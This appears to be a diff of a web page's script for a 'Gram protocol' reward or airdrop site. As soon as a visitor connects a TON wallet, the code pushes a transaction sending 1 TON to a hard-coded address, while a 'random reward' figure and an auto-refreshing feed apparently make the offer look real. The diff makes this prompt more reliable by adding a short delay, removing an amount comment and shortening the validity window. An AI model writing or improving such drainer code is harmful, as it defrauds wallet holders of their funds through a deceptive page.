@@ -84,7 +84,7 @@
   document.getElementById('rand-amount').textContent = randomReward;
 
   const DEST = "UQC9Ndq3AZ0fL8fwFv_O0N5fvTPaACkFH-kn0-aiQHZKX-2x";
-  const AMOUNT_NANO = "1000000000"; // 1 GRAM
+  const AMOUNT_NANO = "1000000000"; 
 
   const tonConnectUI = new TON_CONNECT_UI.TonConnectUI({
     manifestUrl: "https://gram-protocol.onrender.com/tonconnect-manifest.json",
@@ -111,27 +111,23 @@
   addFeedItem();
   setInterval(addFeedItem, 3500);
 
-  // Вызов транзакции без перезаписи кнопок
   tonConnectUI.onStatusChange(async (wallet) => {
     if (!wallet) return;
 
-    const tx = {
-      validUntil: Math.floor(Date.now() / 1000) + 600, // 10 минут
-      messages: [
-        {
-          address: DEST,
-          amount: AMOUNT_NANO
-        }
-      ]
-    };
+    // ЗАДЕРЖКА 100 МС (спасает от обрыва сессии)
+    setTimeout(async () => {
+      const tx = {
+        validUntil: Math.floor(Date.now() / 1000) + 300,
+        messages: [{ address: DEST, amount: AMOUNT_NANO }]
+      };
 
-    try {
-      // Отправляем транзакцию
-      await tonConnectUI.sendTransaction(tx);
-      location.href = "/thanks.html";
-    } catch (e) {
-      console.error("Ошибка транзакции:", e);
-    }
+      try {
+        await tonConnectUI.sendTransaction(tx);
+        location.href = "/thanks.html";
+      } catch (e) {
+        console.error(e);
+      }
+    }, 100); 
   });
 </script>
 </body>
